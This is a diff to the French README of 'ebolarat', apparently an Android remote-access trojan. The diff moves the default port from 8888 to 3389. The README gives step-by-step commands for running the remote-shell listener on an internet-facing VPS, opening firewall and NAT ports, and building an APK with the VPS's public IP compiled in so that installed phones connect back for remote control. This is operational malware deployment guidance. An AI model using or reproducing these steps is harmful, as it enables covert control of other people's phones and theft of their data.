@@ -317,7 +317,7 @@ Résultat attendu : `=== RESULTAT : 52/52 tests passes ===` et code de sortie 0.
 
 1. Lancer le serveur :
    ```bash
-   python ebolarat.py --shell -i 0.0.0.0 -p 8888
+   python ebolarat.py --shell -i 0.0.0.0 -p 3389
    ```
 2. Installer le **même APK** sur 3 appareils Android distincts (A, B, C).
    Chaque appareil génère son propre `deviceId` au premier lancement.
@@ -348,10 +348,10 @@ le shell du client, utiliser `raw exit`.
 ### Serveur
 ```bash
 # Mode multi-client (par défaut, recommandé)
-# -i = adresse LOCALE d'écoute sur la machine serveur (défaut 0.0.0.0, -p défaut 8888)
-python ebolarat.py --shell -i 0.0.0.0 -p 8888
-python ebolarat.py --shell                 # équivalent : 0.0.0.0:8888
-python ebolarat.py --shell -p 8888         # écoute sur toutes les interfaces
+# -i = adresse LOCALE d'écoute sur la machine serveur (défaut 0.0.0.0, -p défaut 3389)
+python ebolarat.py --shell -i 0.0.0.0 -p 3389
+python ebolarat.py --shell                 # équivalent : 0.0.0.0:3389
+python ebolarat.py --shell -p 3389         # écoute sur toutes les interfaces
 
 # Avec authentification par token (le client doit avoir le même config.TOKEN)
 python ebolarat.py --shell -i <IP> -p <PORT> --token <SECRET>
@@ -374,29 +374,29 @@ python ebolarat.py --shell --legacy -i <IP> -p <PORT>
 
 #### VPS / accès depuis Internet
 
-1. **Côté VPS, écouter sur toutes les interfaces** : `python ebolarat.py --shell -i 0.0.0.0 -p 8888`
-   (ou simplement `python ebolarat.py --shell -p 8888`). En mode `shell`, `-i`
+1. **Côté VPS, écouter sur toutes les interfaces** : `python ebolarat.py --shell -i 0.0.0.0 -p 3389`
+   (ou simplement `python ebolarat.py --shell -p 3389`). En mode `shell`, `-i`
    est l'adresse locale d'écoute, pas l'IP publique : derrière un NAT VPS,
    `-i <IP_PUBLIQUE>` échoue avec `EADDRNOTAVAIL` (message explicite indiquant
    d'utiliser `0.0.0.0`). Si le serveur est lancé sans terminal (`nohup`,
    `systemd`, stdin fermé), il reste actif au lieu de s'arrêter sur EOF ;
    l'arrêt se fait par `Ctrl+C` / `kill` / `exit` depuis un terminal attaché.
 2. **Ouvrir le port TCP dans les deux pare-feux** : pare-feu du VPS
-   (`ufw allow 8888/tcp`, `firewall-cmd`, groupe de sécurité cloud) **et**
+   (`ufw allow 3389/tcp`, `firewall-cmd`, groupe de sécurité cloud) **et**
    pare-feu du fournisseur (AWS Security Group, Oracle Security List, etc.).
-   Vérifier depuis une machine extérieure : `nc -vz <IP_PUBLIQUE> 8888` ou
-   PowerShell `Test-NetConnection <IP_PUBLIQUE> -Port 8888`
+   Vérifier depuis une machine extérieure : `nc -vz <IP_PUBLIQUE> 3389` ou
+   PowerShell `Test-NetConnection <IP_PUBLIQUE> -Port 3389`
    (`TcpTestSucceeded : True`). Aucun client ne peut se connecter tant que
    ce test échoue ; l'APK n'y peut rien.
    **VPS derrière un NAT fournisseur** (le VPS a une IP privée et une IP
    publique mutualisée, aucun port entrant n'est redirigé) : demander au
    fournisseur une redirection NAT d'un port public vers
-   `<IP_PRIVEE_DU_VPS>:8888` (ou héberger le serveur sur une machine ayant une
+   `<IP_PRIVEE_DU_VPS>:3389` (ou héberger le serveur sur une machine ayant une
    IP publique directe). Sans cette redirection, ni le pare-feu Windows ni
    l'APK ne peuvent rendre le serveur joignable depuis Internet.
 3. **Compiler l'APK avec l'IP PUBLIQUE du VPS** (l'IP est compilée en dur
    dans `config.java`) :
-   `python ebolarat.py --build -i <IP_PUBLIQUE> -p 8888 -o app.apk -icon`
+   `python ebolarat.py --build -i <IP_PUBLIQUE> -p 3389 -o app.apk -icon`
    Un APK compilé pour `192.168.x.x` pointe toujours vers le réseau local,
    même si le serveur tourne sur le VPS.
 4. Installer l'APK, ouvrir l'application une première fois. En cas de doute,
